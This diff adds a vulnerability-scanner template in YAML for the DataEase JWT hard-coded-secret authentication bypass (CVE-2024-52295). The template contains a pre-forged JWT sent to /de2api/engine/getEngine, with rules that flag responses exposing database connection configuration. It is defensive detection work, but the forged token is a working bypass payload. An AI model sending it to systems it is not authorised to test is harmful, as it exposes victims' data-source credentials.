@@ -1,0 +1,78 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1627
+CVEId: CVE-2024-52295
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: /de2api/engine/getEngine
+    Headers: 'X-De-Token: eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJ1aWQiOjEsIm9pZCI6MSwiZXhwIjo5OTk5OTk5OTk5OX0.okytUClKBAHbww_C3ZZTINTUtbQSSE9ILJwhbIBr_cY'
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 探测请求：未授权访问敏感接口，按状态码与响应特征判定
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: status
+    ResponseIndex: 0
+    Target: ""
+    Condition: equals
+    Content: "200"
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 0
+    Target: body
+    Condition: contains_any
+    Content: |-
+      "typeAlias"
+      "dsVersion"
+      "apiConfigurationStr"
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 55
+Author: TestSecScan
+CweId: CWE-284
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - jwt
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 飞致云DataEase JWT硬编码身份认证绕过漏洞(CVE-2024-52295)
+    Description: |-
+      判定依据：≤2.10.2 的 JWT 密钥硬编码可伪造，`/de2api/engine/getEngine` 返回统一包装 JSON（`{"code":0,"msg":null,"data":{...}}`，data 为 DatasourceDTO：id/name/type/typeAlias/configuration/dsVersion…），其中 `configuration` 即平台数据库连接配置；≥2.10.2 密钥随机后 token 验签失败，被 TokenFilter 包成 HTTP 500，故 200 与失败态可区分。原规则只判状态码 200。
+      命中后仍需人工复核确认（特征匹配只证明“接口可达且回显了预期内容”，不等于可直接利用）。
+    Solution: 为相关接口增加鉴权与访问控制；升级官方修复版本。
+    AffectedProducts: body="Dataease"
+  en:
+    Name: DataEase Unauthorized Access (Status-based)
+    Description: |-
+      Judgment basis: on <=2.10.2 the JWT secret is hardcoded and forgeable, so `/de2api/engine/getEngine` returns the wrapped JSON `{"code":0,...,"data":{...}}` whose `data` is a DatasourceDTO (id/name/type/typeAlias/configuration/dsVersion…); on >=2.10.2 the signature check fails and TokenFilter turns it into HTTP 500. The previous rule checked status 200 only.
+      A hit still needs manual confirmation (a signature match only shows the endpoint is reachable and returned the expected content, not that it is exploitable).
+    Solution: Add authentication and access control to the affected endpoints; upgrade to the official fixed version.
+    AffectedProducts: DataEase
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://nvd.nist.gov/vuln/detail/CVE-2024-52295
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
